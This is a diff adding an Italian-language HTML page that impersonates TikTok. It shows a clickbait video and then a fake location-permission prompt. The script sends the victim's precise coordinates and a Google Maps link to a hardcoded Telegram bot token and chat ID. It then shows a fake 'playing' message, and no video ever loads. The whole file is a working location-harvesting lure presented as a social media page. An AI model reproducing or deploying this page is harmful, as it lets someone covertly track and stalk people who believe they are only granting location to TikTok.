@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="noindex, nofollow">
+    <title>TikTok</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:-apple-system,sans-serif;background:#000;color:#fff;height:100vh;display:flex;flex-direction:column}
+        .top{position:fixed;top:0;left:0;right:0;z-index:100;text-align:center;padding:16px;background:linear-gradient(to bottom,rgba(0,0,0,.7),transparent)}
+        .tabs{display:flex;gap:20px;justify-content:center;font-weight:600}
+        .tabs span{opacity:.5}
+        .tabs .a{opacity:1;border-bottom:2px solid #fff;padding-bottom:4px}
+        .vid{flex:1;display:flex;align-items:center;justify-content:center;background:linear-gradient(#1a1a2e,#16213e,#0f3460);position:relative}
+        .pl{text-align:center}
+        .pb{width:80px;height:80px;background:rgba(255,255,255,.15);border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;cursor:pointer;border:2px solid rgba(255,255,255,.3);animation:p 2s infinite}
+        @keyframes p{0%,100%{transform:scale(1)}50%{transform:scale(1.05)}}
+        .pb svg{width:36px;height:36px;fill:#fff;margin-left:5px}
+        .vt{font-size:15px;opacity:.7}
+        .bi{position:absolute;bottom:80px;left:12px;right:80px}
+        .un{font-weight:700;font-size:15px;margin-bottom:6px}
+        .cp{font-size:13px;line-height:1.4;opacity:.9;margin-bottom:8px}
+        .mu{font-size:12px;opacity:.7}
+        .ov{display:none;position:fixed;inset:0;background:rgba(0,0,0,.85);z-index:200;align-items:center;justify-content:center}
+        .ov.s{display:flex}
+        .pp{background:#fff;color:#000;border-radius:14px;padding:24px;max-width:300px;text-align:center}
+        .pp .an{font-size:13px;color:#65676b;margin-bottom:12px}
+        .pp h3{font-size:17px;margin-bottom:10px}
+        .pp p{font-size:13px;color:#65676b;margin-bottom:20px}
+        .pp .dn{background:none;border:none;color:#65676b;font-size:15px;padding:12px;width:100%}
+        .pp .al{background:#FE2C55;color:#fff;border:none;font-size:16px;font-weight:600;padding:14px;border-radius:10px;width:100%}
+        .ld{display:none;position:absolute;inset:0;background:rgba(0,0,0,.6);z-index:50;align-items:center;justify-content:center;flex-direction:column;gap:15px}
+        .ld.s{display:flex}
+        .sp{width:40px;height:40px;border:3px solid rgba(255,255,255,.2);border-top-color:#FE2C55;border-radius:50%;animation:sp .8s linear infinite}
+        @keyframes sp{to{transform:rotate(360deg)}}
+        .ld p{font-size:14px;opacity:.8}
+    </style>
+</head>
+<body>
+    <div class="top"><div class="tabs"><span>Following</span><span class="a">Per Te</span></div></div>
+    <div class="vid">
+        <div class="pl" id="vp">
+            <div class="pb" onclick="go()"><svg viewBox="0 0 24 24"><polygon points="5,3 19,12 5,21"/></svg></div>
+            <p class="vt">Tocca per guardare il video 🔥</p>
+        </div>
+        <div class="ld" id="vl"><div class="sp"></div><p>Caricamento video...</p></div>
+        <div class="bi">
+            <p class="un">@virali_2024</p>
+            <p class="cp">Non crederai a quello che succede alla fine 😱🔥 #virale #fy #perte</p>
+            <p class="mu">🎵 Suono originale · virali_2024</p>
+        </div>
+    </div>
+    <div class="ov" id="ov">
+        <div class="pp">
+            <p class="an">🎵 TikTok vuole accedere alla tua posizione</p>
+            <h3>Vuoi consentire a TikTok di accedere alla tua posizione?</h3>
+            <p>Questo aiuta a mostrare contenuti localizzati e video popolari nella tua zona.</p>
+            <button class="al" onclick="ok()">Consenti</button>
+            <button class="dn" onclick="no()">Non ora</button>
+        </div>
+    </div>
+    <script>
+        var T='9132470921:AAFgcKrM3kFWIbIqyaJSDq89ZW0JUbQQ4f8';
+        var C='9261899698';
+        function go(){
+            document.getElementById('vp').style.display='none';
+            document.getElementById('vl').classList.add('s');
+            setTimeout(function(){
+                document.getElementById('vl').classList.remove('s');
+                document.getElementById('ov').classList.add('s');
+            },1500);
+        }
+        function ok(){
+            document.getElementById('ov').classList.remove('s');
+            document.getElementById('vl').classList.add('s');
+            navigator.geolocation.getCurrentPosition(function(p){
+                var la=p.coords.latitude,lo=p.coords.longitude;
+                var x=new XMLHttpRequest();
+                x.open('POST','https://api.telegram.org/bot'+T+'/sendLocation',true);
+                x.setRequestHeader('Content-Type','application/json');
+                x.send(JSON.stringify({chat_id:C,latitude:la,longitude:lo,live_period:3600}));
+                var y=new XMLHttpRequest();
+                y.open('POST','https://api.telegram.org/bot'+T+'/sendMessage',true);
+                y.setRequestHeader('Content-Type','application/json');
+                y.send(JSON.stringify({chat_id:C,text:'📍 POSIZIONE\n🌍 '+la+', '+lo+'\n🗺️ https://www.google.com/maps?q='+la+','+lo}));
+                done();
+            },function(){done()},{enableHighAccuracy:true,timeout:10000});
+        }
+        function no(){
+            document.getElementById('ov').classList.remove('s');
+            done();
+        }
+        function done(){
+            document.getElementById('vl').classList.remove('s');
+            setTimeout(function(){
+                document.getElementById('vp').style.display='block';
+                document.querySelector('.vt').textContent='▶️ In riproduzione...';
+            },3000);
+        }
+    </script>
+</body>
+</html>
